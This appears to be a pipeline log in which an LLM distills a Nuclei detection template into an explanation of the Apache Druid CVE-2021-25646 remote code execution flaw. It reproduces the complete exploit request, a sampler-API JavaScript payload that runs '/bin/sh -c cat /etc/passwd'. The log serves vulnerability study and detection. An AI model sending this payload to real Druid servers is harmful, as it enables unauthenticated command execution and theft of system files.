@@ -1,0 +1,66 @@
+2026-08-07 16:22:06,469 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/a5032b272e65250faf1161d46484fb9610fe89d9/http/cves/2021/CVE-2021-25646.yaml...
+2026-08-07 16:22:20,084 - INFO     - Found CVE ID(s): CVE-2021-25646, CVE-2021-25864
+2026-08-07 16:22:20,403 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 16:22:24,470 - INFO     - Distilled thought-template:
+### Vulnerability Class: Remote Code Execution via Insecure Javascript-based Parsing in Apache Druid (CVE-2021-25646, CVE-2021-25864, CWE-732)
+
+**Core Principle / Root Cause**: The vulnerability stems from Apache Druid's default configuration lacking proper authentication/authorization combined with insecure exposure of data ingestion and sampling endpoints (such as the indexer sampler). Specifically, the application allows the use of embedded JavaScript evaluation within parser specifications (`format: "javascript"`), which fails to sandbox user-supplied code execution, leading to arbitrary system command execution with the privileges of the server process.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The target endpoint is the Druid indexer sampler API (`POST /druid/indexer/v1/sampler`).
+- **Payload Structure**: The request payload utilizes a JSON-based indexing specification (`type: "index"`). Within the `dataSchema` configuration, the `parser` is structured with a `parseSpec` where `format` is explicitly set to `javascript`.
+- **Code Injection / RCE Vector**: Inside the JavaScript `function` definition, Java native integration mechanisms are leveraged. The payload instantiates `java.lang.Runtime.getRuntime().exec(...)` to execute operating system commands, reads the resulting process input stream using `java.util.Scanner`, and uses delimiter trickery (`\A`) to extract command output and return it within the sampling results.
+
+**Detection / Verification Strategy**:
+- Send a malicious POST request to the `/druid/indexer/v1/sampler` endpoint containing a JSON payload with a JavaScript-enabled `parseSpec`.
+- The JavaScript payload should attempt to execute a benign, verifiable command (such as reading `/etc/passwd` or echoing a specific test string).
+- Check the HTTP response for a status code of `200 OK`, along with matching JSON keys (`numRowsRead`, `numRowsIndexed`), and look for command execution artifacts (e.g., the regex pattern matching root user entries `root:.*:0:0:` in the response body).
+
+**Concrete Example Analysis**:
+The provided Nuclei template demonstrates the exact exploit payload structure used to trigger RCE against Apache Druid via the sampler API:
+
+```yaml
+http:
+  - raw:
+      - |
+        POST /druid/indexer/v1/sampler HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {
+        "type":"index",
+        "spec":{
+           "ioConfig":{
+              "type":"index",
+              "firehose":{
+                 "type":"local",
+                 "baseDir":"/etc",
+                 "filter":"passwd"
+              }
+           },
+           "dataSchema":{
+              "dataSource":"odgjxrrrePz",
+              "parser":{
+                 "parseSpec":{
+                    "format":"javascript",
+                    "timestampSpec":{
+
+                    },
+                    "dimensionsSpec":{
+
+                    },
+                    "function":"function(){var hTVCCerYZ = new java.util.Scanner(java.lang.Runtime.getRuntime().exec(\"/bin/sh`@~-c`@~cat /etc/passwd\".split(\"`@~\")).getInputStream()).useDelimiter(\"\\A\").next();return {timestamp:\"4137368\",OQtGXcxBVQVL: hTVCCerYZ}}",
+                    "":{
+                       "enabled":"true"
+                    }
+                 }
+              }
+           }
+        },
+        "samplerConfig":{
+           "numRows":10
+        }
+        }
+```
+
+* **Why it works**: Druid evaluates the user-defined JavaScript function string inside the `parseSpec` block without restriction. The script breaks out of the intended data transformation context by calling Java's runtime environment (`java.lang.Runtime.getRuntime().exec`), executes a shell command (`cat /etc/passwd`), and serializes the output back into the response JSON object (`OQtGXcxBVQVL`), allowing an unauthenticated attacker to view sensitive files or run arbitrary commands.
